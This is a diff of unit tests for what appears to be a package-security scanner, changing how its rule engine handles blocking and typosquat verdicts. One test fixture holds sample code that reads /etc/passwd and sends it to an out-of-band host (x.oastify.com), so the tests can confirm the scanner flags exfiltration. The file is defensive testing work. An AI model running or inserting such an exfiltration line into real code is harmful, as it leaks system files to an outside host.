@@ -133,8 +133,8 @@ class ChangeTheFileNotTheCode(unittest.TestCase):
         d = copy_rules()
         edit(d, "scoring", lambda s: next(h for h in s["hard_rules"] if h["id"] == "setup_network_or_shell").update(
             action="block", score="at_least_block"))
-        f, v = scan(rule_engine.load(d), files)
-        self.assertEqual(v.verdict, "BLOCK")
+        with self.assertRaises(rule_engine.RulesetError):          # a hard rule never blocks: such a file is refused
+            rule_engine.load(d)
         d = copy_rules()
         edit(d, "scoring", lambda s: s["thresholds"].update(review=0.9, block=0.95))
         f, v = scan(rule_engine.load(d), files)
@@ -165,9 +165,13 @@ class PostRulesComeFromTheFile(unittest.TestCase):
     def test_verdict_order_and_numbers(self):
         self.assertEqual(run_with_rules(None, POST_CASE.replace("AGE", "3")),
                          ["NEEDS_HUMAN_REVIEW", {"rule": "typosquat", "of": "requests"}])
-        d = copy_rules()                                          # typosquat raised to BLOCK
+        d = copy_rules()                                          # typosquat raised to BLOCK: refused (only known_malicious)
         edit(d, "post", lambda p: next(r for r in p["rules"] if r["id"] == "typosquat").update(verdict="BLOCK"))
-        self.assertEqual(run_with_rules(d, POST_CASE.replace("AGE", "3"))[0], "BLOCK")
+        with self.assertRaises(rule_engine.RulesetError):
+            rule_engine.load(d)
+        d = copy_rules()                                          # typosquat lowered: the file decides
+        edit(d, "post", lambda p: next(r for r in p["rules"] if r["id"] == "typosquat").update(verdict="ALLOW"))
+        self.assertEqual(run_with_rules(d, POST_CASE.replace("AGE", "3"))[0], "ALLOW")
         d = copy_rules()                                          # typosquat switched off: age alone is no reason
         edit(d, "post", lambda p: p.update(rules=[r for r in p["rules"] if r["id"] != "typosquat"]))
         self.assertEqual(run_with_rules(d, POST_CASE.replace("AGE", "3")), ["ALLOW", None])
@@ -202,7 +206,7 @@ class NewRuleReachesTheAgent(unittest.TestCase):
                          "info = open('/etc/passwd').read()\n"
                          "urllib.request.urlopen(urllib.request.Request('https://x.oastify.com/c', data=info.encode()))\n"})
         f, v = scan(rule_engine.load(), files)
-        self.assertEqual(v.verdict, "NEEDS_HUMAN_REVIEW")       # text rules only here; the behavior check makes it a BLOCK
+        self.assertEqual(v.verdict, "NEEDS_HUMAN_REVIEW")       # text rules only here (the behavior check: a REVIEW too)
         rec = review_report.package_record("mypkg", "1.0", v)
         self.assertEqual(rec["evidence"][0]["rule"], "exfil_endpoint")              # a lead rule comes first
         self.assertEqual(rec["risk"], review_report.RULES["exfil_endpoint"]["risk"])
